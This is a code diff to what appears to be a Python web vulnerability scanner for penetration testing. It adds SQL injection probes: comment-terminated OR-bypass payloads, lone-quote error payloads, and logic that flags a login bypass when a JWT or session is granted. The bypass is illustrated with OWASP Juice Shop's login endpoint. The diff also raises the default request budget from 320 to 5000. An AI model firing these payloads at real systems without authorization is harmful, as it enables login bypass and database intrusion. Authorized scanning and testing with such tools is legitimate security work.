@@ -355,7 +355,13 @@ class _Session:
         # probes landed — each new class fans out across ~6-7 param names × 4-7 payloads,
         # and when stacked with the existing 7 classes the old cap sometimes starved the
         # late ones. 320 covers the full probe at ~2.5x the common per-probe ceiling.
-        self.budget = 320
+        # Per-invocation request ceiling. Raised/removed under the same uncap switch
+        # the orchestrator uses (operator directive 2026-12-24) so an exhaustive
+        # per-param SQLi/XSS sweep on one endpoint is never silently truncated.
+        if os.environ.get("VAPT_WEBVULN_UNCAPPED", "1") != "0":
+            self.budget = int(os.environ.get("VAPT_WEB_PROBE_BUDGET", "5000"))
+        else:
+            self.budget = int(os.environ.get("VAPT_WEB_PROBE_BUDGET", "320"))
         self._lock = threading.Lock()
 
     def _record(self, url: str, status: int | None, cls: str, note: str = ""):
@@ -844,7 +850,53 @@ _SQLI_BOOLEAN_PROBES = (
     ('" OR "1"="1',   '" AND "1"="2'),
     ("1 OR 1=1-- ",   "1 AND 1=2-- "),
     ("1' OR '1'='1'-- ",  "1' AND '1'='2'-- "),
+    # Comment-terminated OR-bypass pairs. These matter on login-style queries
+    # `... WHERE email='<x>' AND password='<y>'`, where the trailing `AND
+    # password` clause defeats a non-commenting OR payload (the AND still fails
+    # the login, so `' OR '1'='1` returns 401 the same as baseline). The `-- -`
+    # comment kills the rest of the statement so the OR alone decides the row
+    # set — this is exactly OWASP Juice Shop's `POST /rest/user/login` bypass
+    # (run f5209a9d missed it because no payload commented out the tail). The
+    # FALSE variant keeps the same shape but an always-false predicate.
+    ("' OR 1=1-- -",       "' OR 1=2-- -"),
+    ("') OR ('1'='1'-- -", "') OR ('1'='2'-- -"),
+    ("' OR 1=1#",          "' OR 1=2#"),
 )
+# Unbalanced / syntax-breaking payloads tried on their own: the single most
+# reliable error-based tell on string-concatenated queries. A lone quote turns
+# `LIKE '%<q>%'` into an unterminated literal → SQLite/Sequelize 500 with
+# "unrecognized token" / SequelizeDatabaseError (Juice Shop search), MySQL
+# "syntax error", etc. The balanced OR/AND pairs above never trip this.
+_SQLI_ERROR_PAYLOADS = ("'", "')", "';", "\"", "`", "\\")
+# Response signatures that a login/auth request SUCCEEDED (a session or token was
+# issued) vs FAILED. Used by the auth-bypass detector: baseline/false stay failed,
+# the OR-true payload flips to success → SQLi authentication bypass.
+_AUTH_SUCCESS_RE = re.compile(
+    r'eyJ[A-Za-z0-9_\-]{8,}\.[A-Za-z0-9_\-]{8,}'          # a JWT (header.payload)
+    r'|"(?:authentication|token|accessToken|access_token|id_token|bearer)"\s*:'
+    r'|"success"\s*:\s*true'
+    r'|"status"\s*:\s*"?success',
+    re.IGNORECASE)
+_AUTH_FAIL_RE = re.compile(
+    r'invalid\s+(?:e-?mail|email|user(?:name)?|credential|password|login)'
+    r'|"?(?:error|message)"?\s*[:=]\s*"?[^"]{0,40}(?:unauthor|forbidden|invalid|'
+    r'not\s+authenticated|authentication\s+failed|wrong\s+password)'
+    r'|^\s*unauthorized\s*$',
+    re.IGNORECASE)
+
+
+def _auth_state(status: int, text: str | None):
+    """Classify a response as 'success' (a session/token was granted), 'fail'
+    (an explicit auth rejection) or 'unknown'. Status is primary; body signatures
+    disambiguate a 200 that still carries an error (SPA APIs often 200 everything)."""
+    body = text or ""
+    if status in (401, 403):
+        return "fail"
+    if 200 <= status < 300 and _AUTH_SUCCESS_RE.search(body):
+        return "success"
+    if _AUTH_FAIL_RE.search(body) and not _AUTH_SUCCESS_RE.search(body):
+        return "fail"
+    return "unknown"
 _SQLI_ERROR_SIGS = re.compile(
     r"you have an error in your sql syntax|"
     r"warning:\s*mysql|"
@@ -1109,6 +1161,43 @@ def _probe_sqli_boolean(sess: _Session, base_url: str, pinned_param: str,
         else:
             base_len = 0
             base_status = 0
+        base_auth = _auth_state(base_status,
+                                baseline.text if baseline is not None else None)
+
+        # (0) Unbalanced-quote ERROR probe — most reliable error-based tell. A lone
+        # quote breaks a string-concatenated query; the DBMS error (SQLite/Sequelize
+        # "unrecognized token", MySQL syntax error) or a 2xx->5xx status flip proves
+        # the input reached the SQL layer. This is what catches Juice Shop's
+        # /rest/products/search?q=' which the balanced OR/AND pairs below miss.
+        for _qpl in _SQLI_ERROR_PAYLOADS:
+            r_q = _send(sess, base_url, method, content_type, {p: _qpl},
+                        cls="sqli_boolean")
+            if r_q is None:
+                continue
+            if r_q.text:
+                m = _SQLI_ERROR_SIGS.search(r_q.text)
+                if m:
+                    out.append({"type": "sqli_error", "severity": "high",
+                                "url": base_url, "param": p, "payload": _qpl,
+                                "evidence": f"SQL error on unbalanced payload {_qpl!r}: "
+                                            f"{m.group(0)[:80]}",
+                                "method": method, "confirmed": True})
+                    return out
+            _qst = getattr(r_q, "status_code", 0) or 0
+            if 200 <= base_status < 400 and _qst >= 500:
+                # Confirm: a *balanced* control (doubled quote) should NOT 500, else
+                # the endpoint just errors on everything (not injection).
+                ctrl = _send(sess, base_url, method, content_type, {p: _qpl + _qpl},
+                             cls="sqli_boolean")
+                ctrl_ok = ctrl is not None and 200 <= (getattr(ctrl, "status_code", 0) or 0) < 400
+                if ctrl_ok:
+                    out.append({"type": "sqli_error", "severity": "high",
+                                "url": base_url, "param": p, "payload": _qpl,
+                                "evidence": f"status flip {base_status}->{_qst} on quote "
+                                            f"{_qpl!r}; balanced control stayed 2xx",
+                                "method": method, "confirmed": True})
+                    return out
+
         for true_pl, false_pl in _SQLI_BOOLEAN_PROBES:
             r_t = _send(sess, base_url, method, content_type, {p: true_pl},
                         cls="sqli_boolean")
@@ -1148,6 +1237,38 @@ def _probe_sqli_boolean(sess: _Session, base_url: str, pinned_param: str,
                                                     if ctrl_ok else "")),
                                     "method": method, "confirmed": True})
                         return out
+            t_status = getattr(r_t, "status_code", 0) or 0
+            f_status = getattr(r_f, "status_code", 0) or 0
+            # Auth-bypass: the baseline/false request is REJECTED (401/403 or an explicit
+            # auth-failure body) but the OR-true payload is ACCEPTED (2xx + token/session).
+            # This is the classic SQLi login bypass — OWASP Juice Shop's
+            # `POST /rest/user/login {"email":"' OR 1=1-- -"}` returns an admin JWT while
+            # the false variant stays 401. Strongest possible signal → critical.
+            t_auth = _auth_state(t_status, r_t.text)
+            f_auth = _auth_state(f_status, r_f.text)
+            if t_auth == "success" and (f_auth == "fail" or base_auth == "fail"):
+                out.append({"type": "sqli_auth_bypass", "severity": "critical",
+                            "url": base_url, "param": p, "payload": true_pl,
+                            "evidence": (f"SQLi auth bypass: OR-true payload -> {t_status} "
+                                         f"(session/token granted), false payload -> "
+                                         f"{f_status} (rejected)"),
+                            "method": method, "confirmed": True})
+                return out
+            # Status-differential (boolean-blind): the true payload lands in the 2xx
+            # found-range while the false payload does not (e.g. 200 vs 404/401), so the
+            # injected condition toggled the result set — a blind SQLi tell even when
+            # body lengths are similar.
+            t_2xx = 200 <= t_status < 300
+            f_2xx = 200 <= f_status < 300
+            if (t_status and f_status and t_status < 500 and f_status < 500
+                    and t_2xx != f_2xx):
+                out.append({"type": "sqli_boolean", "severity": "high",
+                            "url": base_url, "param": p, "payload": true_pl,
+                            "evidence": (f"boolean status-differential: true-payload -> "
+                                         f"{t_status}, false-payload -> {f_status} "
+                                         f"(baseline {base_status})"),
+                            "method": method, "confirmed": True})
+                return out
             # Boolean-differential: a true/false pair that produces materially different
             # response bodies is strong evidence that the server condition evaluated the
             # payload. Threshold: absolute diff > max(200 bytes, 20% of baseline).
